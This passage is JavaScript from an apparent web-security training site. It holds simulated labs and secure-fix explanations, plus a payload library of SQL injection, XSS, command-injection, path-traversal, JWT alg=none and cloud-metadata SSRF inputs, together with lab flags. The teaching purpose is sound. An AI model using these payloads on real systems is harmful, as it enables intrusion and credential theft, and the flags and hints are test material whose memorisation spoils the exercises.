+              '<div class="plist" id="in-list"><div class="prow"><span class="pl m">results appear here as the attack runs…</span><span class="st"></span></div></div>' +
+              '<div class="out" id="in-out"><span class="m">Attack idle.</span></div>' +
+              '</div></div>';
+            var sel = el.querySelector('#in-set'), list = el.querySelector('#in-list'), out = el.querySelector('#in-out'), btn = el.querySelector('#in-run');
+            function dec1(s) { try { return decodeURIComponent(s); } catch (e) { return s; } }
+            function attempt(p) {
+              if (p.indexOf("'") !== -1) return { code: 403, len: 27, note: 'WAF: raw quote blocked' };
+              var u1 = dec1(p), u2 = dec1(u1);
+              var taut = /(\bOR\b\s+1\s*=\s*1)/i;
+              var adminBypass = /^admin'\s*--/;
+              if (adminBypass.test(u1) || adminBypass.test(u2) || taut.test(u1) || taut.test(u2)) {
+                return { code: 200, len: 512, ok: true };
+              }
+              return { code: 401, len: 41, note: 'invalid credentials' };
+            }
+            btn.addEventListener('click', function () {
+              var rows = SETS[sel.value] || [];
+              list.innerHTML = '';
+              out.innerHTML = '<span class="m">Running ' + rows.length + ' payloads…</span>';
+              btn.disabled = true;
+              var i = 0, hits = 0, found = false;
+              function step() {
+                if (i >= rows.length) {
+                  btn.disabled = false;
+                  if (!found) out.innerHTML = '<span class="r">✖ No bypass in this set.</span> Every payload returned 401/403 — try the other set.';
+                  return;
+                }
+                var p = rows[i], r = attempt(p);
+                var row = document.createElement('div');
+                row.className = 'prow' + (r.ok ? ' hit' : '');
+                row.innerHTML = '<span class="pl">' + esc(p) + '</span><span class="st">' + (r.ok ? '200 ✓' : r.code) + ' · ' + r.len + 'B</span>';
+                list.appendChild(row);
+                list.scrollTop = list.scrollHeight;
+                if (r.ok && !found) {
+                  found = true;
+                  out.textContent = 'HTTP/1.1 200 OK\nContent-Type: text/html\n\n<h2>Dashboard</h2>Welcome back, <b>admin</b>.\n\n# payload decoded to: admin\'-- -\n# WAF never saw a raw quote.  flag: ' + LAB_FIND('burp-intruder').flag;
+                  win();
+                }
+                i++;
+                setTimeout(step, 22);
+              }
+              step();
+            });
+          }
+        },
+        {
+          id: 'burp-decoder', title: 'Burp · Decoder — Double-encoded Traversal', tag: 'Burp Suite', track: 'Burp Suite', diff: 'medium', points: 15,
+          flag: 'HKS{burp_decoder_252e_5c}',
+          summary: 'The proxy rejects ../ and ..%2F, but the app decodes twice. Encode your traversal one level deeper and send it.',
+          scenario: '<b>Acme Files</b> serves <code>/download?file=</code>. A filter rejects any value containing <code>../</code> or <code>..%2F</code>, then the app decodes the parameter twice before opening the file. Get to <code>/etc/passwd</code>.',
+          tut: [
+            'Send the request to <b>Decoder</b> (or use the pane below).',
+            'Each <b>URL-encode</b> press adds one level — <code>../</code> → <code>..%2F</code> → <code>..%252F</code>.',
+            'Encode twice so the filter sees <code>..%252F</code>, then <b>Send to target</b>.',
+            'The app decodes twice and lands on the real path.'
+          ],
+          hints: [
+            'The filter looks for <code>../</code> and <code>..%2F</code> — not <code>..%252F</code>.',
+            'Two decodes happen inside the app, so encode the payload twice.',
+            'Try: <code>..%252F..%252F..%252F..%252Fetc%252Fpasswd</code>'
+          ],
+          mount: function (el, win) {
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> Burp Decoder — acme-file.test /download</div>' +
+              '<div class="sim-body">' +
+              '<div class="field"><label>Payload</label><input id="dc-p" type="text" value="../../../../etc/passwd" spellcheck="false" autocomplete="off"></div>' +
+              '<div class="row"><button class="btn ghost" id="dc-enc" type="button">URL-encode ▸</button>' +
+              '<button class="btn ghost" id="dc-dec" type="button">◂ URL-decode</button>' +
+              '<button class="btn" id="dc-send" type="button">Send to target ▶</button></div>' +
+              '<div class="qbox">GET /download?file=<span class="k" id="dc-q">…</span> HTTP/1.1<br>Host: acme-file.test</div>' +
+              '<div class="out" id="dc-out"><span class="m">Edit the payload, then send it.</span></div>' +
+              '</div></div>';
+            var p = el.querySelector('#dc-p'), out = el.querySelector('#dc-out'), q = el.querySelector('#dc-q');
+            function paint() { q.textContent = p.value || '…'; }
+            p.addEventListener('input', paint); paint();
+            el.querySelector('#dc-enc').addEventListener('click', function () { p.value = encodeURIComponent(p.value); paint(); });
+            el.querySelector('#dc-dec').addEventListener('click', function () { try { p.value = decodeURIComponent(p.value); } catch (e) {} paint(); });
+            el.querySelector('#dc-send').addEventListener('click', function () {
+              var raw = p.value || '';
+              var blocked = /\.\.\//.test(raw) || /\.\.%2f/i.test(raw);
+              if (blocked) {
+                out.textContent = 'HTTP/1.1 403 Forbidden\n\n# WAF: traversal sequence rejected before the app decoded it.\n# That was the filter, not the file server.';
+                return;
+              }
+              var d1 = raw; try { d1 = decodeURIComponent(raw); } catch (e) {}
+              var d2 = d1; try { d2 = decodeURIComponent(d1); } catch (e) {}
+              if (/\/etc\/(passwd|hosts)/.test(d2) && /\.\./.test(d2)) {
+                out.textContent = 'HTTP/1.1 200 OK\nContent-Type: text/plain\n\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\n\n# resolved path: ' + d2 + '\n# filter saw: ' + raw + '   flag: ' + LAB_FIND('burp-decoder').flag;
+                win();
+              } else {
+                out.textContent = 'HTTP/1.1 404 Not Found\n\n# decoded once: ' + d1 + '\n# decoded twice: ' + d2 + '\n# still not a readable path — encode one level deeper.';
+              }
+            });
+          }
+        },
+        {
+          id: 'burp-interceptor', title: 'Burp · Proxy — Intercept the Response', tag: 'Burp Suite', track: 'Burp Suite', diff: 'hard', points: 25,
+          flag: 'HKS{burp_response_tamper_f0}',
+          summary: 'The admin UI trusts a role field in the JSON response. Intercept the response and change it before it reaches the browser.',
+          scenario: '<b>Acme Portal</b> decides what to render from <code>role</code> and <code>isAdmin</code> in the response body. The server checked your session, but the browser believes whatever the response says. Turn Intercept on, load the page, edit the response, forward it.',
+          tut: [
+            'Proxy → Options → <b>Intercept responses</b> on.',
+            'Load <code>/account</code>; the response is held before it reaches the browser.',
+            'Edit <code>"role":"user"</code> → <code>"role":"admin"</code> and <code>"isAdmin":false</code> → <code>true</code>.',
+            'Click <b>Forward</b> — the client now renders the admin panel.'
+          ],
+          hints: [
+            'The response body is plain JSON, and the page decides authorization from it.',
+            'Nothing stops you changing what the browser receives.',
+            'Set both <code>"role":"admin"</code> and <code>"isAdmin":true</code>.'
+          ],
+          mount: function (el, win) {
+            var BODY = '{"user":"guest_4821","role":"user","isAdmin":false,"plan":"free"}';
+            el.innerHTML =
+              '<div class="sim"><div class="sim-bar"><span class="dots"><i></i><i></i><i></i></span> Burp Proxy — acme-portal.test /account</div>' +
+              '<div class="sim-body">' +
+              '<div class="row" style="align-items:center;margin-bottom:4px"><label style="display:flex;gap:8px;align-items:center;color:#cdd5e3;font-size:12px;text-transform:none;letter-spacing:0"><input type="checkbox" id="ip-on" checked> Intercept responses</label>' +
+              '<button class="btn" id="ip-load" type="button">Load /account ▶</button></div>' +
+              '<div id="ip-wrap" style="display:none"><div class="field" style="margin-top:8px"><label>Intercepted response — edit, then Forward</label>' +
+              '<textarea id="ip-res" spellcheck="false" style="min-height:130px;font-size:12px"></textarea></div>' +
+              '<button class="btn green" id="ip-fwd" type="button">Forward ▶</button></div>' +
+              '<div class="out" id="ip-out"><span class="m">Intercept armed — no response captured yet.</span></div>' +
+              '</div></div>';
+            var on = el.querySelector('#ip-on'), wrap = el.querySelector('#ip-wrap'), res = el.querySelector('#ip-res'),
+                out = el.querySelector('#ip-out'), fwd = el.querySelector('#ip-fwd');
+            el.querySelector('#ip-load').addEventListener('click', function () {
+              if (!on.checked) {
+                out.textContent = 'HTTP/1.1 200 OK\n\n' + BODY + '\n\n# forwarded untouched — role is still "user". Turn Intercept on to change it.';
+                return;
+              }
+              wrap.style.display = 'block';
+              res.value = 'HTTP/1.1 200 OK\nContent-Type: application/json\nContent-Length: ' + BODY.length + '\n\n' + BODY;
+              out.innerHTML = '<span class="m">Response held in Proxy — edit it, then Forward.</span>';
+            });
+            fwd.addEventListener('click', function () {
+              var txt = res.value || '', parts = txt.split(/\r?\n\r?\n/), body = parts.length > 1 ? parts.slice(1).join('\n\n') : '';
+              var o = null;
+              try { o = JSON.parse(body); } catch (e) { out.textContent = 'HTTP/1.1 502 Bad Gateway\n\n# response body is no longer valid JSON — the browser gets an error page.'; return; }
+              var admin = (String(o.role || '').toLowerCase() === 'admin') || o.isAdmin === true;
+              if (admin) {
+                out.textContent = 'HTTP/1.1 200 OK\n\n' + body + '\n\n# browser rendered: <div class="admin-panel">Admin console</div>\n# the server never authorized this — the client trusted the body.  flag: ' + LAB_FIND('burp-interceptor').flag;
+                win();
+              } else {
+                out.textContent = 'HTTP/1.1 200 OK\n\n' + body + '\n\n# browser rendered: "You do not have access." — role is still "user".';
+              }
+            });
+          }
+        }
+      ];
+
+      /* ───────────────────── teaching layer ─────────────────────
+         One entry per lab: the bug class, the mechanism (why the code
+         is wrong), the real-world impact, the secure pattern, and a
+         one-line fix used in the debrief. Text only — rendered escaped. */
+      var TEACH = {
+        'xss-reflected': {
+          cwe: 'CWE-79 · cross-site scripting, reflected',
+          concept: 'The server copies your search term straight into the HTML it returns. The browser cannot tell your text from the site’s own markup, so a tag you send becomes a tag it executes.',
+          impact: 'Script runs with the target site’s origin: steal session cookies and tokens, rewrite the page, log keystrokes, or act as the victim. Delivering it is just a crafted link.',
+          fix: 'Encode on output for the exact context — HTML text, attribute, JS string, URL — and never build HTML by concatenation. Use escape-html or a templating engine that escapes by default, add a strict Content-Security-Policy, and keep session cookies HttpOnly.\n\n// safe — the value is data, never markup\nel.textContent = "Results for " + q;\n\n// unsafe — the value becomes markup\nel.innerHTML = "Results for " + q;',
+          fixShort: 'output-encode by context (or use textContent) and never innerHTML; add CSP.'
+        },
+        'xss-stored': {
+          cwe: 'CWE-79 · cross-site scripting, stored',
+          concept: 'Your message is saved and later rendered into the page for every visitor. The payload is not in the link you send — it is in the database, so it fires for anyone who opens the board, including staff who review entries.',
+          impact: 'Persistent compromise of every visitor’s session — mass cookie theft, actions performed as admins, redirects to malware. No crafted link needed once it is stored.',
+          fix: 'Escape untrusted data at render time; if HTML is genuinely required, sanitize on input with an allow-list (DOMPurify) and store the sanitized result. Store text where you can, and serve a strict CSP so inline script cannot run even when a sink is missed.\n\nconst safe = DOMPurify.sanitize(msg, { ALLOWED_TAGS: ["b","i","a"] });',
+          fixShort: 'store text, escape on render, allow-list any HTML with DOMPurify, add CSP.'
+        },
+        'sqli-login': {
+          cwe: 'CWE-89 · SQL injection',
+          concept: 'The login query is built by pasting your username and password into one SQL string. A quote in your input closes the string literal early, so everything after it is read as SQL. -- comments out the password check.',
+          impact: 'Authentication bypass, then read/write on the whole database: password hashes, customer records, and often OS command execution through database features. One of the highest-impact web bugs there is.',
+          fix: 'Use parameterized queries (prepared statements) so input is bound as data and can never change the query’s structure. Never concatenate SQL. Run the app on a least-privilege database account and return generic login errors.\n\n// safe — input can never become SQL syntax\nawait db.query("SELECT id FROM users WHERE username = ? AND password_hash = ?", [u, hash(p)]);',
+          fixShort: 'parameterized queries — bind input as data and never concatenate SQL.'
+        },
+        'cmd-injection': {
+          cwe: 'CWE-78 · OS command injection',
+          concept: 'The handler shells out with "ping -c 1 " + your input. The shell treats ; && | and $() as syntax, so your text is not one argument — it is additional commands, run with the web server’s privileges.',
+          impact: 'Remote code execution on the server: read files, pivot to internal services, install persistence. Usually the top of the impact scale.',
+          fix: 'Never hand user input to a shell. Call a program with an argument array and no shell (child_process.execFile or spawn with shell:false), and validate the value against a strict allow-list first.\n\n// safe — no shell, host is exactly one argv entry\nexecFile("ping", ["-c", "1", host], cb);',
+          fixShort: 'execFile/spawn with an argv array and shell:false, plus an allow-list.'
+        },
+        'idor': {
+          cwe: 'CWE-639 · authorization bypass through user-controlled key (IDOR)',
+          concept: 'The API looks up whatever id you put in the URL and returns the record. It checks that you are signed in, but never that the object belongs to you — object-level authorization is missing from the read.',
+          impact: 'Read and often modify other users’ data by changing a number: profiles, invoices, messages, admin records. Trivial to exploit and extremely common in real applications.',
+          fix: 'Enforce object-level authorization on every access: compare the record’s owner with the session user on the server, or scope the query by owner. Unpredictable ids are defence-in-depth, not the control.\n\n// safe — the row cannot be another user’s\nSELECT * FROM profiles WHERE id = ? AND owner_id = ?',
+          fixShort: 'check ownership server-side on every object read and write.'
+        },
+        'path-traversal': {
+          cwe: 'CWE-22 · path traversal',
+          concept: 'The download joins your filename onto a base directory and opens the result. ../ means "parent directory", so enough of them climb out of /var/www/files and reach any readable path. The code never confirms the resolved path is still inside the base.',
+          impact: 'Read any file the service can reach: source code, configuration, credentials, SSH keys, /etc/passwd — the foothold for a full compromise.',
+          fix: 'Resolve the real path and reject it unless it stays inside the base directory; prefer mapping an opaque id to a stored file; reject absolute paths and null bytes.\n\nconst p = path.resolve(BASE, name);\nif (!p.startsWith(BASE + path.sep)) return res.sendStatus(403);',
+          fixShort: 'canonicalize, then require the resolved path to stay inside the base directory.'
+        },
+        'jwt-none': {
+          cwe: 'CWE-347 · improper verification of cryptographic signature',
+          concept: 'A JWT declares its own signing algorithm in the header. This verifier reads alg and trusts it — so alg:"none" tells it "this token has no signature, do not check one", and the payload you wrote is accepted as-is.',
+          impact: 'Complete authentication bypass: forge a token for any user and any role. Every API that trusts this verifier is effectively open.',
+          fix: 'Pin the expected algorithm in code and verify the signature; reject alg:none outright. Pass an explicit allow-list to a maintained JWT library — never the value from the header.\n\njwt.verify(token, SECRET, { algorithms: ["HS256"] });',
+          fixShort: 'pin the algorithm server-side, verify the signature, reject "none".'
+        },
+        'ssrf': {
+          cwe: 'CWE-918 · server-side request forgery',
+          concept: 'The image fetcher requests whatever URL you give it — from inside the network. A block-list that names localhost and 127.0.0.1 misses the link-local metadata address 169.254.169.254, which hands out cloud instance credentials.',
+          impact: 'Read cloud credentials and internal services, then pivot into the account. On AWS and GCP the metadata service is often the fastest route to full cloud takeover.',
+          fix: 'Allow-list destinations instead of block-listing. Resolve DNS and reject every private, loopback, link-local and metadata address — re-checking each resolved address to stop DNS rebinding — disable redirects, and require IMDSv2. Never let user input choose the host.\n\n// an allow-list cannot miss a range the way a deny-list does\nconst ok = ALLOWED_HOSTS.has(u.hostname);',
+          fixShort: 'allow-list hosts and IPs, deny link-local/metadata, re-check after DNS.'
+        },
+        'burp-repeater': {
+          cwe: 'CWE-472 · external control of assumed-immutable web parameter',
+          concept: 'Checkout prices the order from unitPrice in the JSON body. Burp Repeater lets you edit that number and resend. The server never re-looks-up the price for the SKU, so the client decides what it pays.',
+          impact: 'Buy anything for any price, or set a negative total for credit. A business-logic flaw that bypasses payment entirely — and it needs no special tooling beyond devtools.',
+          fix: 'Never trust prices, totals or discounts from the client. Look the price up on the server from the SKU, compute the total there, and sign or tokenize the cart so the amount cannot be altered in transit.\n\nconst price = await getPrice(sku);      // server source of truth\nconst total = price * qty;',
+          fixShort: 'price from the SKU on the server; ignore client-supplied totals.'
+        },
+        'burp-intruder': {
+          cwe: 'CWE-89 · SQL injection behind a filter that inspects the wrong representation',
+          concept: 'A WAF blocks requests containing a raw quote. But the WAF inspects the wire bytes while the app URL-decodes the value first. One level of encoding slips past the filter and arrives as a quote inside the query.',
+          impact: 'Any filter that inspects a different representation than the code consumes can be bypassed. The underlying injection is still there — the WAF was only a false sense of safety.',
+          fix: 'Fix the injection itself with parameterized queries and treat the WAF as defence-in-depth, never as the control. Normalize and validate after decoding, exactly once and in one place, so the value checked is the value used.\n\nconst v = normalize(decodeOnce(raw));   // the value you validate is the value you use',
+          fixShort: 'parameterize the query, normalize once before validating; the WAF is not the fix.'
+        },
+        'burp-decoder': {
+          cwe: 'CWE-22 · path traversal through double encoding',
+          concept: 'The filter rejects ../ and ..%2F, then the app decodes the parameter twice. Double-encoding (..%252F) does not match the filter but decodes back to ../ inside the app — the filter checked a different string than the one that gets opened.',
+          impact: 'The same arbitrary file read as plain traversal: credentials, keys and source code. Encoding tricks do not create the bug, they only walk around the thing meant to hide it.',
+          fix: 'Decode exactly once, then validate the fully-decoded value after canonicalization — never decode twice. Resolve and confine the path to the base directory, or allow-list file names.\n\nconst once = decodeURIComponent(raw);          // once, not twice\nconst p = path.resolve(BASE, once);\nif (!p.startsWith(BASE + path.sep)) throw new Error("403");',
+          fixShort: 'decode once, canonicalize, confine the path to the base directory.'
+        },
+        'burp-interceptor': {
+          cwe: 'CWE-602 · client-side enforcement of server-side security',
+          concept: 'The browser decides what to show from role and isAdmin in the response. Intercepting that response and editing it makes the client render the admin panel — but whether that is a real vulnerability depends entirely on whether the server checks too.',
+          impact: 'If the server enforces authorization, editing the response only changes your own view — a UI illusion. If it does not (or the response itself already carried privileged data), you have admin. The lesson is that any authorization decided in the client is no authorization at all.',
+          fix: 'Enforce authorization on the server for every request and every field. The client may hide UI, but it must never be the gate. Return only the data the caller is entitled to, and never send role/isAdmin for the UI to police.\n\n// server, on every admin request\nif (!req.user || !req.user.isAdmin) return res.sendStatus(403);',
+          fixShort: 'authorize on the server for every request; the client is not a gate.'
+        }
+      };
+
+      /* Payload library: clicking a chip fills the lab’s own field.
+         The learner still presses the lab’s button — the point is to
+         see the payload, not to have the lab solve itself. */
+      var EXAMPLES = {
+        'xss-reflected': [
+          { l: '<img onerror>', v: '<img src=x onerror=__labXss()>', s: '#xs-q' },
+          { l: '<svg onload>', v: '<svg onload=__labXss()>', s: '#xs-q' },
+          { l: 'attribute breakout', v: '"><script>__labXss()<\/script>', s: '#xs-q' },
+          { l: 'benign control', v: 'shoes', s: '#xs-q' }
+        ],
+        'xss-stored': [
+          { l: '<img onerror>', v: '<img src=x onerror=__labStored()>' , s: '#gb-m' },
+          { l: '<svg onload>', v: '<svg onload=__labStored()>' , s: '#gb-m' }
+        ],
+        'sqli-login': [
+          { l: "admin' --", v: "admin' -- " , s: '#sq-u' },
+          { l: "' OR 1=1 --", v: "' OR 1=1 -- " , s: '#sq-u' },
+          { l: "' OR '1'='1' --", v: "' OR '1'='1' -- " , s: '#sq-u' },
+          { l: 'wrong password', v: "admin' AND '1'='2" , s: '#sq-u' }
+        ],
+        'cmd-injection': [
+          { l: '; cat flag.txt', v: '127.0.0.1; cat flag.txt' , s: '#ci-h' },
+          { l: '&& cat flag.txt', v: '127.0.0.1 && cat flag.txt' , s: '#ci-h' },
+          { l: '$(cat flag.txt)', v: '$(cat flag.txt)' , s: '#ci-h' },
+          { l: '; id', v: '127.0.0.1; id' , s: '#ci-h' }
+        ],
+        'idor': [
+          { l: 'your record 1003', v: '/api/profile/1003' , s: '#id-p' },
+          { l: 'neighbour 1002', v: '/api/profile/1002' , s: '#id-p' },
+          { l: 'admin 1001', v: '/api/profile/1001' , s: '#id-p' }
+        ],
+        'path-traversal': [
+          { l: '../../../flag.txt', v: '../../../flag.txt' , s: '#pt-p' },
+          { l: '../../../etc/passwd', v: '../../../etc/passwd' , s: '#pt-p' },
+          { l: 'url-encoded', v: '..%2F..%2F..%2Fflag.txt' , s: '#pt-p' }
+        ],
+        'jwt-none': [
+          { l: 'header: alg=none', v: '{"alg":"none","typ":"JWT"}', s: '#j-h' },
+          { l: 'payload: role=admin', v: '{"sub":"guest","role":"admin","iat":1766000000}', s: '#j-p' }
+        ],
+        'ssrf': [
+          { l: 'metadata root', v: 'http://169.254.169.254/latest/meta-data/' , s: '#ss-u' },
+          { l: 'iam creds', v: 'http://169.254.169.254/latest/meta-data/iam/security-credentials/' , s: '#ss-u' },
+          { l: 'blocked: localhost', v: 'http://127.0.0.1:8080/admin' , s: '#ss-u' }
+        ],
+        'burp-decoder': [
+          { l: 'double-encoded', v: '..%252F..%252F..%252F..%252Fetc%252Fpasswd' },
+          { l: 'plain (blocked)', v: '../../../../etc/passwd' }
+        ]
+      };
+
+      /* ───────────────────────── state ───────────────────────── */
+      var STORE_KEY = 'hakster_labs_progress_v1';
+      var done = {};
+      try { done = JSON.parse(localStorage.getItem(STORE_KEY) || '{}') || {}; } catch (e) { done = {}; }
+      var currentId = null;
+
+      /* ───────────────────── academy catalogue (scraped 2026-12-13) ───────────────────── */
+      /* Public PortSwigger Web Security Academy lab index: [category, id, [[title, path, level]]].
+         Metadata only — every row links out to the real lab. Regenerate with scripts/scrape-ps-labs.cjs. */
+      var ACADEMY=[["SQL injection","sql-injection",[["SQL injection vulnerability in WHERE clause allowing retrieval of hidden data","/web-security/sql-injection/lab-retrieve-hidden-data","a"],["SQL injection vulnerability allowing login bypass","/web-security/sql-injection/lab-login-bypass","a"],["SQL injection attack, querying the database type and version on Oracle","/web-security/sql-injection/examining-the-database/lab-querying-database-version-oracle","p"],["SQL injection attack, querying the database type and version on MySQL and Microsoft","/web-security/sql-injection/examining-the-database/lab-querying-database-version-mysql-microsoft","p"],["SQL injection attack, listing the database contents on non-Oracle databases","/web-security/sql-injection/examining-the-database/lab-listing-database-contents-non-oracle","p"],["SQL injection attack, listing the database contents on Oracle","/web-security/sql-injection/examining-the-database/lab-listing-database-contents-oracle","p"],["SQL injection UNION attack, determining the number of columns returned by the query","/web-security/sql-injection/union-attacks/lab-determine-number-of-columns","p"],["SQL injection UNION attack, finding a column containing text","/web-security/sql-injection/union-attacks/lab-find-column-containing-text","p"],["SQL injection UNION attack, retrieving data from other tables","/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables","p"],["SQL injection UNION attack, retrieving multiple values in a single column","/web-security/sql-injection/union-attacks/lab-retrieve-multiple-values-in-single-column","p"],["Blind SQL injection with conditional responses","/web-security/sql-injection/blind/lab-conditional-responses","p"],["Blind SQL injection with conditional errors","/web-security/sql-injection/blind/lab-conditional-errors","p"],["Visible error-based SQL injection","/web-security/sql-injection/blind/lab-sql-injection-visible-error-based","p"],["Blind SQL injection with time delays","/web-security/sql-injection/blind/lab-time-delays","p"],["Blind SQL injection with time delays and information retrieval","/web-security/sql-injection/blind/lab-time-delays-info-retrieval","p"],["Blind SQL injection with out-of-band interaction","/web-security/sql-injection/blind/lab-out-of-band","p"],["Blind SQL injection with out-of-band data exfiltration","/web-security/sql-injection/blind/lab-out-of-band-data-exfiltration","p"],["SQL injection with filter bypass via XML encoding","/web-security/sql-injection/lab-sql-injection-with-filter-bypass-via-xml-encoding","p"]]],["Cross-site scripting","cross-site-scripting",[["Reflected XSS into HTML context with nothing encoded","/web-security/cross-site-scripting/reflected/lab-html-context-nothing-encoded","a"],["Stored XSS into HTML context with nothing encoded","/web-security/cross-site-scripting/stored/lab-html-context-nothing-encoded","a"],["DOM XSS in document.write sink using source location.search","/web-security/cross-site-scripting/dom-based/lab-document-write-sink","a"],["DOM XSS in innerHTML sink using source location.search","/web-security/cross-site-scripting/dom-based/lab-innerhtml-sink","a"],["DOM XSS in jQuery anchor href attribute sink using location.search source","/web-security/cross-site-scripting/dom-based/lab-jquery-href-attribute-sink","a"],["DOM XSS in jQuery selector sink using a hashchange event","/web-security/cross-site-scripting/dom-based/lab-jquery-selector-hash-change-event","a"],["Reflected XSS into attribute with angle brackets HTML-encoded","/web-security/cross-site-scripting/contexts/lab-attribute-angle-brackets-html-encoded","a"],["Stored XSS into anchor href attribute with double quotes HTML-encoded","/web-security/cross-site-scripting/contexts/lab-href-attribute-double-quotes-html-encoded","a"],["Reflected XSS into a JavaScript string with angle brackets HTML encoded","/web-security/cross-site-scripting/contexts/lab-javascript-string-angle-brackets-html-encoded","a"],["DOM XSS in document.write sink using source location.search inside a select element","/web-security/cross-site-scripting/dom-based/lab-document-write-sink-inside-select-element","p"],["DOM XSS in AngularJS expression with angle brackets and double quotes HTML-encoded","/web-security/cross-site-scripting/dom-based/lab-angularjs-expression","p"],["Reflected DOM XSS","/web-security/cross-site-scripting/dom-based/lab-dom-xss-reflected","p"],["Stored DOM XSS","/web-security/cross-site-scripting/dom-based/lab-dom-xss-stored","p"],["Reflected XSS into HTML context with most tags and attributes blocked","/web-security/cross-site-scripting/contexts/lab-html-context-with-most-tags-and-attributes-blocked","p"],["Reflected XSS into HTML context with all tags blocked except custom ones","/web-security/cross-site-scripting/contexts/lab-html-context-with-all-standard-tags-blocked","p"],["Reflected XSS with some SVG markup allowed","/web-security/cross-site-scripting/contexts/lab-some-svg-markup-allowed","p"],["Reflected XSS in canonical link tag","/web-security/cross-site-scripting/contexts/lab-canonical-link-tag","p"],["Reflected XSS into a JavaScript string with single quote and backslash escaped","/web-security/cross-site-scripting/contexts/lab-javascript-string-single-quote-backslash-escaped","p"],["Reflected XSS into a JavaScript string with angle brackets and double quotes HTML-encoded and single quotes escaped","/web-security/cross-site-scripting/contexts/lab-javascript-string-angle-brackets-double-quotes-encoded-single-quotes-escaped","p"],["Stored XSS into onclick event with angle brackets and double quotes HTML-encoded and single quotes and backslash escaped","/web-security/cross-site-scripting/contexts/lab-onclick-event-angle-brackets-double-quotes-html-encoded-single-quotes-backslash-escaped","p"],["Reflected XSS into a template literal with angle brackets, single, double quotes, backslash and backticks Unicode-escaped","/web-security/cross-site-scripting/contexts/lab-javascript-template-literal-angle-brackets-single-double-quotes-backslash-backticks-escaped","p"],["Exploiting cross-site scripting to steal cookies","/web-security/cross-site-scripting/exploiting/lab-stealing-cookies","p"],["Exploiting cross-site scripting to capture passwords","/web-security/cross-site-scripting/exploiting/lab-capturing-passwords","p"],["Exploiting XSS to bypass CSRF defenses","/web-security/cross-site-scripting/exploiting/lab-perform-csrf","p"],["Reflected XSS with AngularJS sandbox escape without strings","/web-security/cross-site-scripting/contexts/client-side-template-injection/lab-angular-sandbox-escape-without-strings","e"],["Reflected XSS with AngularJS sandbox escape and CSP","/web-security/cross-site-scripting/contexts/client-side-template-injection/lab-angular-sandbox-escape-and-csp","e"],["Reflected XSS with event handlers and href attributes blocked","/web-security/cross-site-scripting/contexts/lab-event-handlers-and-href-attributes-blocked","e"],["Reflected XSS in a JavaScript URL with some characters blocked","/web-security/cross-site-scripting/contexts/lab-javascript-url-some-characters-blocked","e"],["Reflected XSS protected by very strict CSP, with dangling markup attack","/web-security/cross-site-scripting/content-security-policy/lab-very-strict-csp-with-dangling-markup-attack","p"],["Reflected XSS protected by CSP, with CSP bypass","/web-security/cross-site-scripting/content-security-policy/lab-csp-bypass","e"]]],["Cross-site request forgery (CSRF)","cross-site-request-forgery-csrf",[["CSRF vulnerability with no defenses","/web-security/csrf/lab-no-defenses","a"],["CSRF where token validation depends on request method","/web-security/csrf/bypassing-token-validation/lab-token-validation-depends-on-request-method","p"],["CSRF where token validation depends on token being present","/web-security/csrf/bypassing-token-validation/lab-token-validation-depends-on-token-being-present","p"],["CSRF where token is not tied to user session","/web-security/csrf/bypassing-token-validation/lab-token-not-tied-to-user-session","p"],["CSRF where token is tied to non-session cookie","/web-security/csrf/bypassing-token-validation/lab-token-tied-to-non-session-cookie","p"],["CSRF where token is duplicated in cookie","/web-security/csrf/bypassing-token-validation/lab-token-duplicated-in-cookie","p"],["SameSite Lax bypass via method override","/web-security/csrf/bypassing-samesite-restrictions/lab-samesite-lax-bypass-via-method-override","p"],["SameSite Strict bypass via client-side redirect","/web-security/csrf/bypassing-samesite-restrictions/lab-samesite-strict-bypass-via-client-side-redirect","p"],["SameSite Strict bypass via sibling domain","/web-security/csrf/bypassing-samesite-restrictions/lab-samesite-strict-bypass-via-sibling-domain","p"],["CSRF where Referer validation depends on header being present","/web-security/csrf/bypassing-referer-based-defenses/lab-referer-validation-depends-on-header-being-present","p"],["CSRF with broken Referer validation","/web-security/csrf/bypassing-referer-based-defenses/lab-referer-validation-broken","p"]]],["Clickjacking","clickjacking",[["Basic clickjacking with CSRF token protection","/web-security/clickjacking/lab-basic-csrf-protected","a"],["Clickjacking with form input data prefilled from a URL parameter","/web-security/clickjacking/lab-prefilled-form-input","a"],["Clickjacking with a frame buster script","/web-security/clickjacking/lab-frame-buster-script","a"],["Exploiting clickjacking vulnerability to trigger DOM-based XSS","/web-security/clickjacking/lab-exploiting-to-trigger-dom-based-xss","p"],["Multistep clickjacking","/web-security/clickjacking/lab-multistep","p"]]],["DOM-based vulnerabilities","dom-based-vulnerabilities",[["DOM XSS using web messages","/web-security/dom-based/controlling-the-web-message-source/lab-dom-xss-using-web-messages","p"],["DOM XSS using web messages and a JavaScript URL","/web-security/dom-based/controlling-the-web-message-source/lab-dom-xss-using-web-messages-and-a-javascript-url","p"],["DOM XSS using web messages and JSON.parse","/web-security/dom-based/controlling-the-web-message-source/lab-dom-xss-using-web-messages-and-json-parse","p"],["DOM-based open redirection","/web-security/dom-based/open-redirection/lab-dom-open-redirection","p"],["DOM-based cookie manipulation","/web-security/dom-based/cookie-manipulation/lab-dom-cookie-manipulation","p"],["Exploiting DOM clobbering to enable XSS","/web-security/dom-based/dom-clobbering/lab-dom-xss-exploiting-dom-clobbering","e"],["Clobbering DOM attributes to bypass HTML filters","/web-security/dom-based/dom-clobbering/lab-dom-clobbering-attributes-to-bypass-html-filters","e"]]],["Cross-origin resource sharing (CORS)","cross-origin-resource-sharing-cors",[["CORS vulnerability with basic origin reflection","/web-security/cors/lab-basic-origin-reflection-attack","a"],["CORS vulnerability with trusted null origin","/web-security/cors/lab-null-origin-whitelisted-attack","a"],["CORS vulnerability with trusted insecure protocols","/web-security/cors/lab-breaking-https-attack","e"]]],["XML external entity (XXE) injection","xml-external-entity-xxe-injection",[["Exploiting XXE using external entities to retrieve files","/web-security/xxe/lab-exploiting-xxe-to-retrieve-files","a"],["Exploiting XXE to perform SSRF attacks","/web-security/xxe/lab-exploiting-xxe-to-perform-ssrf","a"],["Blind XXE with out-of-band interaction","/web-security/xxe/blind/lab-xxe-with-out-of-band-interaction","p"],["Blind XXE with out-of-band interaction via XML parameter entities","/web-security/xxe/blind/lab-xxe-with-out-of-band-interaction-using-parameter-entities","p"],["Exploiting blind XXE to exfiltrate data 